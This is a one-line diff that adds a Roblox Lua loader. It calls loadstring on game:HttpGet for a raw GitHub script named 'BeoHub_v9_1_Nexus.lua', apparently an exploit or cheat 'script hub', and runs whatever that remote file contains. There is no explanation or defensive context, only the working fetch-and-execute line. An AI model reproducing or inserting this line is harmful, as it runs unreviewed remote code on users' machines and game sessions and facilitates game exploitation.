@@ -1,0 +1,1 @@
+loadstring(game:HttpGet("https://raw.githubusercontent.com/hayaccphuhhhs-droid/Bb/refs/heads/main/BeoHub_v9_1_Nexus.lua"))()
